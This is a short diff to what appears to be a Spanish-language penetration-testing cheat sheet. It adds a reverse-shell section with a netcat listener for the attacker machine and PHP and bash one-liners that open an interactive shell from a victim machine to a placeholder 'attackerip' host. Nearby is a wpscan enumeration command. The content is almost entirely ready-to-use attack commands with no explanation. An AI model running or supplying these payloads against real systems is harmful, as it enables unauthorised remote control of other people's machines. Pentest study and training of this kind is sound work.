@@ -30,6 +30,16 @@ Vulnerabilidades web
 # Wordpress scaner
 
 ` wpscan –url http://IP/ –enumerate p`
+# Reverse shell
+
+Maquina atacante:
+
+` nc -vlp 8080`
+
+Maquina victima
+
+`php -r '$sock=fsockopen("attackerip",8080);exec("/bin/sh -i <&3 >&3 2>&3");'`
+`bash -i >& /dev/tcp/attackerip/8080 0>&1`
 
 # [ tips and tricks ](https://jivoi.github.io/2015/07/01/pentest-tips-and-tricks/)
 
